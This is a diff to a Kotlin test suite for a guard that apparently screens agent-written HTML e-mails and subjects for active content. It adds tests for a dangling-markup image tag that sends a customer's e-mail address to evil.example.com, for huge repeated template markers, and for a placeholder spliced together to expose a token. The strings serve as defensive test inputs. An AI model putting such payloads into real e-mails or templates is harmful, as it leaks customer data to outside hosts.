@@ -4,6 +4,8 @@ import io.kotest.assertions.throwables.shouldNotThrowAny
 import io.kotest.assertions.throwables.shouldThrow
 import io.kotest.assertions.withClue
 import io.kotest.core.spec.style.StringSpec
+import org.junit.jupiter.api.assertTimeoutPreemptively
+import java.time.Duration
 
 class ActiveContentGuardTest :
     StringSpec({
@@ -65,6 +67,14 @@ class ActiveContentGuardTest :
             )
         }
 
+        "an agent cannot write the mark of the end of the text to hide a tag that is not closed" {
+            val mark = "<agent-text-end></agent-text-end>"
+            shouldRefuse("$mark<img src=\"//evil.example.com/?", "$mark<!-- the rest of the page")
+            // Reason: the footer with the link for unsubscription is added to the e-mail and closes the attribute.
+            val email = "<p>Hi</p>$mark<img src=\"//evil.example.com/?u={{email}}&x="
+            shouldThrow<ToolInputException> { guard.requireSafeEmail("", email) }
+        }
+
         "a page with many nested forbidden elements needs little memory" {
             shouldRefuse("<svg>".repeat(150) + "x".repeat(190_000), "<svg></svg>".repeat(17_000))
         }
@@ -76,6 +86,20 @@ class ActiveContentGuardTest :
             listOf("<style></style><script></script>", "<html><body onload=\"alert(1)\">x</body></html>").forEach {
                 withClue(it) { shouldThrow<ToolInputException> { guard.requireSafeEmail("", it) } }
             }
+        }
+
+        "an e-mail with very many marks of optional parts is refused quickly" {
+            assertTimeoutPreemptively(Duration.ofSeconds(5)) {
+                listOf("{{#a}}".repeat(33_000), "{{#a".repeat(49_000)).forEach {
+                    shouldThrow<ToolInputException> { guard.requireSafeEmail("", it) }
+                }
+            }
+            shouldNotThrowAny { guard.requireSafeEmail("", "<p>{{#name}}Dear {{name}}{{/name}}</p>".repeat(50)) }
+        }
+
+        "a subject cannot join optional parts into another placeholder" {
+            shouldNotThrowAny { guard.requireSafeSubject("{{#name}}{{name}}, {{/name}}news from {{webName}}") }
+            shouldThrow<ToolInputException> { guard.requireSafeSubject("{{token{{#webName}}{{/webName}}Url}}") }
         }
 
         "data of a customer in an e-mail cannot be sent to another website" {
